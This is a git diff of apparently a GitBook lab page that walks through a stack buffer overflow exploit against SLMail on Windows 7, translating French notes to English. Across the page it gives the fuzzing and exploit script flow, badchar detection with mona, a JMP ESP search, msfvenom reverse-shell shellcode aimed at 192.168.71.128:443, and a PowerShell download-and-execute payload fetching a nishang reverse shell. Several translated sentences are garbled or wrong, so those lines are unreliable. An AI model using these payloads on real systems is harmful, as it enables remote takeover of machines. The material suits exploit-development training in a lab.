@@ -1,11 +1,14 @@
 ---
+description: >-
+  Offensive security notes for SLMail, with practical commands, exploitation
+  workflow, validation steps, and pentesting context.
 icon: envelope
 layout:
   width: default
   title:
     visible: true
   description:
-    visible: true
+    visible: false
   tableOfContents:
     visible: true
   outline:
@@ -26,16 +29,16 @@ layout:
 
 <summary>Installation de l'environnement Buffer Overflow</summary>
 
-1. Téléchargez la machine [Windows 7 Basic 32 bits](https://lecrabeinfo.net/telecharger/windows-7-edition-familiale-basique-sp1-x86) :
-2. À l'intérieur de la machine, téléchargez le [debugger ](https://www.immunityinc.com/products/debugger/):
-3. Une fois installé, exécutez la commande suivante dans le terminal :
+1. Download the machine [Windows 7 Basic 32 bits](https://lecrabeinfo.net/telecharger/windows-7-edition-familiale-basique-sp1-x86):
+2. Inside the machine, download the [debugger ](https://www.immunityinc.com/products/debugger/):
+3. Once you have installed it, execute the following command in the terminal:
 
 ```bash
 bcdedit.exe /set {current} nx AlwaysOff
 ```
 
-4. Copiez ce [script ](https://www.immunityinc.com/products/debugger/)dans un fichier .py :
-5. Collez le script dans `c:\Program Files\Immunity Inc\Immunity Debugger\PyCommands`
+4. Copy this [script ](https://www.immunityinc.com/products/debugger/) to a.py file:
+5. Paste the script into `c:\Program Files\Immunity Inc\Immunity Debugger\PyCommands`
 6. Finalement on devra installer [slmail](https://slmail.software.informer.com/download/) :
 
 ![](<../../../.gitbook/assets/Pasted image 20231215185617.png>)
@@ -45,16 +48,16 @@ bcdedit.exe /set {current} nx AlwaysOff
 ## Phase initiale de Fuzzing et prise de contrôle du registre EIP:
 
 {% hint style="success" %}
-Pendant la phase initiale de l'exploitation d'un dépassement de tampon, l'une des premières tâches consiste à déterminer les limites du programme cible. Cela s'accomplit en testant l'introduction de caractères excédentaires dans divers champs d'entrée du programme, tels que des chaînes de texte ou des fichiers, jusqu'à ce que la détection d'une altération ou d'une défaillance de l'application se produise. Une fois que la limite du champ d'entrée est identifiée, l'étape suivante consiste à découvrir le décalage (offset), représentant le nombre exact de caractères nécessaires pour provoquer une altération dans le programme et ainsi écraser la valeur du registre EIP (Extended Instruction Pointer). Ce registre, pointant vers l'adresse mémoire de la prochaine instruction à exécuter, est crucial. Dans une exploitation réussie du dépassement de tampon, sa valeur est remplacée par une adresse contrôlée par l'attaquant, permettant l'exécution de code malveillant. Ainsi, l'objectif lors de la détermination du décalage est de spécifier la quantité exacte de caractères à introduire pour écraser la valeur du registre EIP, pointant ainsi vers l'adresse mémoire contrôlée par l'attaquant. Avec cette information, l'attaquant peut concevoir un exploit personnalisé pour le programme cible, prenant ainsi le contrôle du registre EIP et permettant l'exécution de code malveillant.
+During the initial phase of exploitation of a buffer overflow, the first steps consist of determining the limits of the program. This is accomplished by testing the introduction of extracharacters into various program input fields, such as text strings or files, until tampering or application failure is detected. Since the limit of the input field is identified, the next step consists of discovering the offset (offset), representing the exact name of the characters necessary to cause an alteration in the program and also overwriting the value of the EIP (Extended Instruction Pointer) registration. This registrar, pointing to the memory address of the next instruction to be executed, is crucial. In a successful exploitation of buffer passing, its value is replaced by an address controlled by the attacker, allowing the execution of malicious code. So, the goal when determining the offset is to specify the exact amount of characters to introduce to overwrite the EIP register value, thereby pointing to the memory address controlled by the attacker. With this information, you can design a personal exploit for the target program, also controlling the EIP registration and allowing the execution of malicious code.
 {% endhint %}
 
-* Dans l'Immunity Debugger, nous sélectionnons le SL mail :
+* In the Immunity Debugger, we select the SL mail:
 
 <figure><img src="../../../.gitbook/assets/Pasted image 20231215190137.png" alt="" width="457"><figcaption></figcaption></figure>
 
 <figure><img src="../../../.gitbook/assets/Pasted image 20231215191905.png" alt="" width="563"><figcaption></figcaption></figure>
 
-* Nous allons créer un script en Python qui automatise la découverte du nombre d'octets nécessaires pour provoquer un crash du programme.
+* We will now create a script in Python that will automate the discovery of the name of the octets necessary to cause a crash of the program.
 
 ```python
 #!/usr/bin/python3
@@ -91,13 +94,13 @@ if __name__ == '__main__':
 
 <figure><img src="../../../.gitbook/assets/Pasted image 20231215200528.png" alt="" width="563"><figcaption></figcaption></figure>
 
-Comme nous sommes sur Windows, nous utiliserons un outil de Metasploit.
+As we are on Windows, we will use a tool from Metasploit.
 
 ```bash
 /usr/share/metasploit-framework/tools/exploit/pattern_create.rb
 ```
 
-Exemple avec 5000 caractères :
+Example with 5000 characters:
 
 <figure><img src="../../../.gitbook/assets/Pasted image 20231215201532.png" alt="" width="563"><figcaption></figcaption></figure>
 
@@ -129,16 +132,16 @@ if __name__ == '__main__':
     exploit()
 ```
 
-*   Le service a planté, mais ce qui nous intéresse, c'est la valeur EIP :
+* The service crashed, but what we are interested in is the EIP value:
 
     <br>
 
     <figure><img src="../../../.gitbook/assets/Pasted image 20231215202537.png" alt="" width="563"><figcaption></figcaption></figure>
-* Avec le script suivant également de Metasploit, nous lui passons ceci, le EIP, et il nous calcule le nombre maximum de caractères de tampon possibles : `/usr/share/metasploit-framework/tools/exploit/pattern_offset.rb`
+* With the following script also from Metasploit, we pass this, the EIP, and it calculates the maximum number of possible buffer characters: `/usr/share/metasploit-framework/tools/exploit/pattern_offset.rb`
 
 <div data-full-width="true"><figure><img src="../../../.gitbook/assets/Pasted image 20231215202729.png" alt=""><figcaption></figcaption></figure></div>
 
-* Donc, une fois que nous connaissons le décalage (offset), le script suivant va injecter 4 caractères B pour voir si cela fonctionne ou non :
+* So once we know the offset, the following script will inject 4 B characters to see if it works or not:
 
 ```python
 #!/usr/bin/python3
@@ -170,17 +173,17 @@ if __name__ == '__main__':
     exploit()
 ```
 
-* Nous voyons que le EIP correspond à la lettre B quatre fois (42424242) :
+*We see that the EIP corresponds to the letter B four times (42424242):
 
 <figure><img src="../../../.gitbook/assets/Pasted image 20231215210032.png" alt="" width="563"><figcaption></figcaption></figure>
 
-## Allocation d'espace pour le Shellcode:
+## Space allocation for Shellcode:
 
 {% hint style="success" %}
-Une fois que l'offset a été trouvé et que la valeur du registre EIP a été écrasée lors d'un débordement de tampon, le processus suivant consiste à localiser dans la mémoire la représentation des caractères saisis dans le champ d'entrée. Suite à cette altération du registre EIP, les caractères supplémentaires introduits dans le champ d'entrée sont repérés au début de la pile (stack) dans le registre ESP (Extended Stack Pointer), comme observé via Immunity Debugger. ESP, un registre CPU, gère la pile dans un programme, une zone de mémoire temporaire stockant les valeurs et adresses de retour des fonctions. L'étape suivante implique l'injection d'un shellcode, des instructions de bas niveau correspondant à une action malveillante, à l'emplacement mémoire identifié. Le shellcode est placé dans la pile à la même adresse que les caractères altérés, exploitant ainsi le débordement de tampon pour exécuter le code malveillant et prendre le contrôle du système. Il est crucial de concevoir le shellcode avec précaution pour éviter toute détection malveillante, en garantissant sa compatibilité avec l'architecture CPU et le système d'exploitation ciblés. En résumé, l'allocation d'espace pour le shellcode requiert l'identification précise de l'emplacement mémoire des caractères altérés dans le débordement de tampon, suivi de l'injection stratégique du shellcode malveillant. Toutefois, la conception du shellcode doit prendre en compte la détection de caractères indésirables (badchars), et nous aborderons dans la prochaine étape la manière de les détecter et de générer un shellcode exempt de ces éléments.
+Once the offset has been found and the EIP register value has been overwritten during a buffer overflow, the next process consists of locating into memory the representation of the characters entered in the input field. Following this alteration of the EIP register, additional characters introduced in the input field are identified at the start of the stack in the ESP (Extended Stack Pointer) register, as observed via Immunity Debugger. ESP, a CPU register, manages the stack in a program, a temporary memory zone storing the values ​​​​and addresses to return the functions. The next step involves the injection of a shellcode, the instructions on the base level corresponding to a malicious action, the location where it is identified. The shellcode is placed in the stack at the address that the altered characters are, also exploiting the buffer overflow to execute the malicious code and turn on the control of the system. It is crucial to design the shellcode with precautions to avoid all malicious detection, in guaranteeing compatibility with the CPU architecture and the targeted exploitation system. In summary, the space allocation for the shellcode requires precise identification of the memory location of the other characters in the buffer overflow, followed by strategic injection of the malicious shellcode. However, shellcode design must take into account the detection of unwanted characters (badchars), and we will discuss in the next step how to detect them and generate shellcode free of theseelements.
 {% endhint %}
 
-Maintenant, avec le script suivant, nous allons voir ce qui se passe si nous créons un débordement de tampon après EIP où tout ce contenu est stocké (sur la pile) :
+Maintenant, with the following script, we will now see that it happens if we do not create a buffer spill after EIP or all the contents are in stock (on the pile):
 
 ```python
 #!/usr/bin/python3
@@ -211,24 +214,24 @@ if __name__ == '__main__':
 
 <figure><img src="../../../.gitbook/assets/Pasted image 20231215211303.png" alt="" width="563"><figcaption></figcaption></figure>
 
-Si nous examinons plus d'informations à gauche avec le suivi du vidage mémoire (follow in dump) :
+If we look at more information on the left with follow in dump:
 
 <figure><img src="../../../.gitbook/assets/Pasted image 20231215211653.png" alt="" width="563"><figcaption></figcaption></figure>
 
-## Génération de Bytearrays et détection de badchars:
+## Generation of Bytearrays and detection of badchars:
 
 {% hint style="success" %}
-Lors de la création de notre shellcode malveillant pour exploiter le dépassement de tampon, il est possible que le programme cible n'interprète pas correctement certains caractères, appelés "badchars", pouvant entraîner l'échec du shellcode ou la fermeture inattendue du programme. Afin de prévenir ces problèmes, il est essentiel d'identifier et d'éliminer ces badchars du shellcode. Dans cette démarche, nous explorons, à l'aide d'Immunity Debugger et de la fonction Mona, la génération de différents tableaux de bytes avec une représentation presque complète de tous les caractères. Ensuite, nous repérons les caractères que le programme cible ne peut interpréter. Une fois ces badchars identifiés, nous les excluons du shellcode final, générant ainsi une nouvelle version sans ces caractères. Pour détecter les badchars, diverses techniques sont employées, comme l'introduction de tableaux de bytes avec des caractères hexadécimaux consécutifs, permettant d'identifier les caractères problématiques. Ces caractères apparaissent dans la pile (ESP), où nous observons quels caractères ne sont pas représentés, identifiant ainsi les badchars.
+When creating malicious shellcode to exploit the buffer overflow, the target program may fail to interpret specific bytes, known as badchars. These bytes can break the shellcode or crash the program unexpectedly. To avoid this, identify and remove badchars before generating the final payload. With Immunity Debugger and Mona, generate a full bytearray, send it through the vulnerable buffer, and compare the bytes that land in ESP. Any byte that is missing or altered must be excluded from the final shellcode.
 {% endhint %}
 
-* Nous utilisons la commande suivante pour créer un dossier de travail avec Mona sur le bureau :
+*We use the following command to create a work folder with Mona on the desktop:
 
 <pre><code><strong>!mona config -set workingfolder C:\Users\Jordan\Desktop\Analysis
 </strong></code></pre>
 
 <figure><img src="../../../.gitbook/assets/Pasted image 20231216162932.png" alt="" width="563"><figcaption></figcaption></figure>
 
-* Avec la commande suivante, les fichiers sont créés :
+* With the following command, the files are created:
 
 ```
 !mona bytearray -cpb '\x00'
@@ -236,17 +239,17 @@ Lors de la création de notre shellcode malveillant pour exploiter le dépasseme
 
 <figure><img src="../../../.gitbook/assets/Pasted image 20231216164439.png" alt="" width="563"><figcaption></figcaption></figure>
 
-* Pour transférer les fichiers, nous pouvons créer un serveur SMB avec la commande suivante :
+* To transfer the files, we can create an SMB server with the following command:
 
 <pre><code><strong>impacket-smbserver smbFolder $(pwd) -smb2support
 </strong></code></pre>
 
 <figure><img src="../../../.gitbook/assets/Pasted image 20231216164726.png" alt="" width="563"><figcaption></figcaption></figure>
 
-*   Dans l'explorateur de fichiers, nous saisissons l'adresse IP et collons le fichier bytearray créé :<br>
+* In File Explorer we enter the IP address and paste the created bytearray file:<br>
 
     <figure><img src="../../../.gitbook/assets/Pasted image 20231216164919.png" alt="" width="563"><figcaption></figcaption></figure>
-* Maintenant, cette chaîne doit être collée dans le script (en ajoutant un 'b' à chaque ligne pour indiquer qu'elle est en mode octets) :
+* Now this string must be pasted into the script (adding a 'b' to each line to indicate that it is in byte mode):
 
 <figure><img src="../../../.gitbook/assets/Pasted image 20231216165116.png" alt="" width="563"><figcaption></figcaption></figure>
 
@@ -288,20 +291,20 @@ if __name__ == '__main__':
     exploit()
 ```
 
-* Nous effectuons un follow in dump de l'ESP :
+* We carry out a follow in dump of the ESP:
 
 <figure><img src="../../../.gitbook/assets/Pasted image 20231216173642.png" alt="" width="563"><figcaption></figcaption></figure>
 
-* Là, nous pouvons voir les caractères indésirables (qu'il ne peut pas interpréter) :
+* There we can see the unwanted characters (which it cannot interpret):
 
-Nous saisissons la commande suivante avec le numéro de l'ESP (précédé de 0x et la comparaison avec le bytearray.bion) pour voir quels sont les caractères qu'il n'interprète pas correctement :
+We now display the command below with the ESP number (preceded by 0x and the comparison with the bytearray.bion) to see the characters that can be interpreted correctly:
 
 <pre><code><strong>!mona compare -a 0x00E8A128 -f C:\Users\Jordan\Desktop\Analysis\bytearray.bin
 </strong></code></pre>
 
 <figure><img src="../../../.gitbook/assets/Pasted image 20231216174534.png" alt="" width="563"><figcaption></figcaption></figure>
 
-* Avec cette commande, nous indiquons de ne pas supprimer les caractères indésirables du fichier bytearray :
+* With this command we indicate not to remove unwanted characters from the bytearray file:
 
 ```
 !mona bytearray -cpb '\x00\x0a'
@@ -309,14 +312,14 @@ Nous saisissons la commande suivante avec le numéro de l'ESP (précédé de 0x 
 
 <figure><img src="../../../.gitbook/assets/Pasted image 20231216174847.png" alt="" width="563"><figcaption></figcaption></figure>
 
-* Nous le refaisons et il détecte de nouveaux caractères indésirables :
+* We redo it and it detects new unwanted characters:
 
 <pre><code><strong>!mona compare -a 0x0210A128 -f C:\Users\Jordan\Desktop\Analysis\bytearray.bin
 </strong></code></pre>
 
 <figure><img src="../../../.gitbook/assets/Pasted image 20231216175436.png" alt=""><figcaption></figcaption></figure>
 
-* Et nous mettons à jour à nouveau le bytearray :
+*And we update the bytearray again:
 
 ```
 !mona bytearray -cpb '\x00\x0a\x0d'
@@ -324,17 +327,17 @@ Nous saisissons la commande suivante avec le numéro de l'ESP (précédé de 0x 
 
 <figure><img src="../../../.gitbook/assets/Pasted image 20231216175616.png" alt=""><figcaption></figcaption></figure>
 
-* Si nous le refaisons, aucune erreur n'apparaît plus :
+* If we do it again, no error appears anymore:
 
 <figure><img src="../../../.gitbook/assets/Pasted image 20231216180035.png" alt=""><figcaption></figcaption></figure>
 
-## Recherche d'OpCodes pour accéder à l'ESP et charger notre Shellcode :
+## Searching for OpCodes to access the ESP and load our Shellcode:
 
 {% hint style="success" %}
-Une fois que le shellcode malveillant a été généré et que les caractères indésirables (badchars) ont été identifiés, la prochaine étape consiste à orienter le flux du programme vers le shellcode pour son interprétation. L'objectif est de diriger le registre EIP vers une adresse mémoire contenant un opcode effectuant un saut vers le registre ESP (JMP ESP), là où réside le shellcode, étant donné qu'il n'est pas possible initialement de faire pointer directement le registre EIP vers le shellcode. La recherche de l'opcode JMP ESP peut être effectuée à l'aide d'outils tels que mona.py, qui permettent de localiser des opcodes dans des modules spécifiques de la mémoire du programme cible. Une fois l'opcode 'JMP ESP' trouvé, il est possible de substituer la valeur du registre EIP par l'adresse mémoire contenant cet opcode, autorisant ainsi le saut vers le registre ESP et l'exécution du shellcode malveillant. Cette technique de recherche d'opcodes vise à orienter le flux du programme vers le shellcode afin de permettre son interprétation, en utilisant l'opcode JMP ESP pour effectuer le saut vers l'adresse mémoire du registre ESP où réside le shellcode.
+After generating the shellcode and identifying the badchars, redirect execution flow to the shellcode. The goal is to overwrite EIP with a memory address that contains a `JMP ESP` instruction, because the shellcode resides in ESP and EIP cannot reliably point to it directly. Use tools such as `mona.py` to search loaded modules for a usable `JMP ESP` opcode. Once the address is found, place it in EIP so execution jumps to ESP and runs the shellcode.
 {% endhint %}
 
-* La commande suivante génère un code shell Windows x86, utilisant une connexion inversée TCP vers l'adresse IP 192.168.71.128 sur le port 443, avec un encodage shikata\_ga\_nai et excluant les badchars.
+* The command below generates a Windows x86 shell code, using a reverse TCP connection to the IP address 192.168.71.128 on port 443, with a shikata\_ga\_nai encoding and excluding badcharts.
 
 ```css
 msfvenom -p windows/shell_reverse_tcp --platform windows -a x86 LHOST=192.168.71.128 LPORT=443 -f c -e x86/shikata_ga_nai -b '\x00\x0a\x0d' EXITFUNC=thread
@@ -342,25 +345,25 @@ msfvenom -p windows/shell_reverse_tcp --platform windows -a x86 LHOST=192.168.71
 
 <figure><img src="../../../.gitbook/assets/Pasted image 20231217235542.png" alt="" width="563"><figcaption></figcaption></figure>
 
-* Maintenant, avec la commande **!mona modules**, nous allons rechercher un module sans protection dont la valeur est false :
+* Now, with the **!mona modules** command, we will search for an unprotected module whose value is false:
 
 <figure><img src="../../../.gitbook/assets/Pasted image 20231219000022.png" alt=""><figcaption></figcaption></figure>
 
-* Nous recherchons un jmp esp, qui se traduirait par "\xFF\xE4" :
+* We are looking for a jmp esp, which would translate to "\xFF\xE4":
 
 <figure><img src="../../../.gitbook/assets/Pasted image 20231219000541.png" alt=""><figcaption></figcaption></figure>
 
-* Avec la commande suivante, nous devrions choisir l'un de ces modules sans protection et sans Bad char :
+* With the following command we should choose one of these modules without protection and without Bad char:
 
 <figure><img src="../../../.gitbook/assets/Pasted image 20231219001020.png" alt="" width="563"><figcaption></figcaption></figure>
 
-* Dans ce cas, nous choisissons le dernier, qui est "0x5f4c4d13". Nous allons créer un point d'arrêt pour vérifier si le flux du programme passe correctement par là :
+* In this case we choose the last one, which is "0x5f4c4d13". We will create a breakpoint to check if the program flow passes through it correctly:
 
 <figure><img src="../../../.gitbook/assets/Pasted image 20231219001607.png" alt=""><figcaption></figcaption></figure>
 
 <figure><img src="../../../.gitbook/assets/Pasted image 20231219001804.png" alt=""><figcaption></figcaption></figure>
 
-* Avec ce script, nous parviendrons à changer l'EIP à celui qui nous intéresse :
+* With this script we will manage to change the EIP to the one that interests us:
 
 ```python
 #!/usr/bin/python3
@@ -416,21 +419,21 @@ if __name__ == '__main__':
     exploit()
 ```
 
-* Maintenant, notre EIP a été changé et il suffirait de faire un "step into" :
+* Now our EIP has been changed and all we need to do is step into:
 
 <figure><img src="../../../.gitbook/assets/Pasted image 20231219004019.png" alt=""><figcaption></figcaption></figure>
 
-* Maintenant, si nous faisons un suivi du dump de l'ESP, le code shell serait représenté :
+* Now, if we follow the ESP dump, the shell code would be represented:
 
 <figure><img src="../../../.gitbook/assets/Pasted image 20231219004316.png" alt=""><figcaption></figcaption></figure>
 
-## Utilisation de NOPs, déplacements de la pile et interprétation du Shellcode pour obtenir une RCE (exécution de code à distance).
+## Using NOPs, stack placements and Shellcode interpretation to obtain an RCE (distance code execution).
 
-* Il ne nous l'interprète pas :
+* He does not interpret it to us:
 
 <figure><img src="../../../.gitbook/assets/Pasted image 20231219010229.png" alt=""><figcaption></figcaption></figure>
 
-* Nous allons modifier le script en ajoutant ce NOP de la manière suivante :
+* Now let's modify the script by adding this NOP in the following way:
 
 <figure><img src="../../../.gitbook/assets/Pasted image 20231219010636.png" alt=""><figcaption></figcaption></figure>
 
@@ -490,21 +493,21 @@ if __name__ == '__main__':
     exploit()
 ```
 
-* Si nous le refaisons, il l'interprète parfaitement :
+* If we do it again, it interprets it perfectly:
 
 <figure><img src="../../../.gitbook/assets/Pasted image 20231219010940.png" alt=""><figcaption></figcaption></figure>
 
-## Modification du Shellcode pour contrôler la commande que vous souhaitez exécuter:
+## Modification of the Shellcode to control the command that you can execute:
 
 {% hint style="success" %}
-En complément des charges utiles utilisées précédemment, il est possible d'exploiter des charges utiles telles que "windows/exec" pour incorporer directement la commande à exécuter dans la variable CMD de la charge utile. Cette approche permet la création d'un nouveau shellcode qui, lors de son interprétation, exécute directement l'instruction souhaitée. Le payload "windows/exec" de Metasploit autorise l'exécution d'une commande arbitraire sur la machine cible, nécessitant la spécification de la commande à travers la variable CMD. Lors de la génération du shellcode via msfvenom, le paramètre "-p windows/exec CMD=\<commande>" sert à préciser la commande à exécuter. Après la génération du shellcode avec la commande désirée, la technique de dépassement de tampon peut être employée pour substituer le registre EIP, dirigeant ainsi le flux du programme vers le shellcode. Lors de l'interprétation du shellcode, la commande spécifiée dans la variable CMD sera alors exécutée directement.
+Besides reverse shell payloads, the `windows/exec` payload can embed a command directly through the `CMD` option. This creates shellcode that executes the chosen command when it runs. Generate it with `msfvenom -p windows/exec CMD="<command>"`, then use the same buffer overflow technique to overwrite EIP and redirect execution to the shellcode.
 {% endhint %}
 
-* Téléchargez ce [script ](https://raw.githubusercontent.com/samratashok/nishang/master/Shells/Invoke-PowerShellTcp.ps1)et nommez-le PS.ps1
+* Download this [script ](https://raw.githubusercontent.com/samratashok/nishang/master/Shells/Invoke-PowerShellTcp.ps1) and name it PS.ps1
 
-Ajoutez ceci à la fin du script : `PS > Invoke-PowerShellTcp -Reverse -IPAddress 192.168.71.128 -Port 443`
+Add this to the end of the script: `PS > Invoke-PowerShellTcp -Reverse -IPAddress 192.168.71.128 -Port 443`
 
-* Générez le code shell :
+* Generate the shell code:
 
 ```bash
 msfvenom -p windows/exec CMD="powershell IEX(New-Object Net.WebClient).downloadString('http://192.168.71.128/PS.ps1')" --platform windows -a x86 -f c -e x86/shikata_ga_nai -b '\x00\x0a\x0d' EXITFUNC=thread
